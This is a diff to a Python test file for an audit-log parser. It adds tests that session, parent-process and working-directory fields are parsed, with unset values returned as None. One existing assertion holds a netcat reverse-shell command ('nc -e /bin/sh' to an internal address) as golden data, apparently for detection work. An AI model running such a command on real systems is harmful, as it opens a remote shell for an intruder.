@@ -119,3 +119,19 @@ def test_golden_record_as_emitted_under_the_rules_parses():
     assert ev["comm"] == "nc"
     assert ev["exe"] == "/usr/bin/nc"
     assert ev["args"] == ["nc", "-e", "/bin/sh", "10.0.0.5"]
+
+
+def test_lineage_fields_are_carried():
+    syscall = SYSCALL.replace("auid=0", "ses=12 auid=0")
+    cwd = f'type=CWD msg=audit(1700000000.123:4567): cwd={"/srv/my app".encode().hex()}'
+    ev = parse_event([syscall, EXECVE, cwd])
+    assert (ev["ppid"], ev["ses"], ev["cwd"]) == (1000, 12, "/srv/my app")
+    assert ev["success"] is True
+
+
+def test_missing_or_unset_lineage_is_none_not_a_guess():
+    daemon = SYSCALL.replace("auid=0", "ses=4294967295 auid=0")
+    assert parse_event([daemon, EXECVE])["ses"] is None
+    bare = 'type=SYSCALL msg=audit(1.1:1): syscall=59 pid=5 uid=0 comm="x" exe="/x"'
+    ev = parse_event([bare])
+    assert (ev["ppid"], ev["ses"], ev["cwd"]) == (None, None, None)
